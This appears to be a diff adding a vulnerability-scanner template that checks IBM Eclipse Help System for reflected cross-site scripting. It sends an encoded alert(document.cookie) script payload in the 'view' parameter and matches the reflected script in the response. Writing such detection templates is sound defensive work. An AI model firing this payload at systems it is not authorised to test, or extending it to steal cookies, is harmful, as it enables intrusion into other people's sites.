@@ -1,0 +1,28 @@
+id: eclipse-help-system-xss
+info:
+  name: IBM Eclipse Help System - Cross-Site Scripting
+  severity: high
+  tags:
+  - ibm
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/help/index.jsp?view=%3Cscript%3Ealert(document.cookie)%3C/script%3E'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <script>alert(document.cookie)</script>
+    - file not found
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
